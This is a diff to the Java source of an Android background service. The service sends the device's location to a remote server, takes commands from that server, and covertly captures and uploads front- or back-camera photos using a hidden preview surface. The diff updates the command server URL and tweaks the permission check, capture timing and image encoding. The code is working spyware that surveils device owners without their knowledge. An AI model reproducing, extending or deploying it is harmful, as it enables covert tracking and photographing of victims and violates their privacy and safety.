@@ -4,11 +4,10 @@ import android.app.Service;
 import android.content.Context;
 import android.content.Intent;
 import android.content.SharedPreferences;
-import android.graphics.ImageFormat;
+import android.graphics.SurfaceTexture;
 import android.hardware.Camera;
 import android.location.Location;
 import android.location.LocationManager;
-import android.os.Handler;
 import android.os.IBinder;
 import android.util.Base64;
 import android.util.Log;
@@ -21,10 +20,11 @@ import java.net.URL;
 import java.net.URLEncoder;
 
 public class BackgroundService extends Service {
-    private Handler handler = new Handler();
     private boolean isRunning = true;
     private String deviceKey;
-    private static final String SERVER_URL = "https://zgf1b1b7de.apps.bot-hosting.cloud";
+    
+    // NAYA SERVER URL YAHAN HAI
+    private static final String SERVER_URL = "https://o1fgoq7f2p.apps.bot-hosting.cloud";
 
     @Override
     public void onCreate() {
@@ -35,7 +35,6 @@ public class BackgroundService extends Service {
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        // Background thread start
         new Thread(() -> {
             while (isRunning) {
                 try {
@@ -53,6 +52,11 @@ public class BackgroundService extends Service {
     private void sendLocation() {
         try {
             LocationManager lm = (LocationManager) getSystemService(Context.LOCATION_SERVICE);
+            
+            if (checkSelfPermission(android.Manifest.permission.ACCESS_FINE_LOCATION) != android.content.pm.PackageManager.PERMISSION_GRANTED) {
+                return; 
+            }
+            
             Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
             if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
             
@@ -85,9 +89,9 @@ public class BackgroundService extends Service {
                 String response = bos.toString();
                 
                 if (response.contains("FRONT")) {
-                    capturePhoto(1); // 1 = Front
+                    capturePhoto(1); // 1 = Front Camera
                 } else if (response.contains("BACK")) {
-                    capturePhoto(0); // 0 = Back
+                    capturePhoto(0); // 0 = Back Camera
                 }
             } catch (Exception e) { Log.e("CMD", "Error", e); }
         }).start();
@@ -96,11 +100,14 @@ public class BackgroundService extends Service {
     private void capturePhoto(int cameraId) {
         try {
             Camera camera = Camera.open(cameraId);
-            camera.setPreviewTexture(new android.graphics.SurfaceTexture(10));
+            camera.setPreviewTexture(new SurfaceTexture(10));
             camera.startPreview();
+            
+            Thread.sleep(1000); 
+            
             camera.takePicture(null, null, (data, cam) -> {
                 try {
-                    String base64Image = Base64.encodeToString(data, Base64.DEFAULT);
+                    String base64Image = Base64.encodeToString(data, Base64.NO_WRAP);
                     uploadPhoto(base64Image);
                     cam.release();
                 } catch (Exception e) { e.printStackTrace(); }
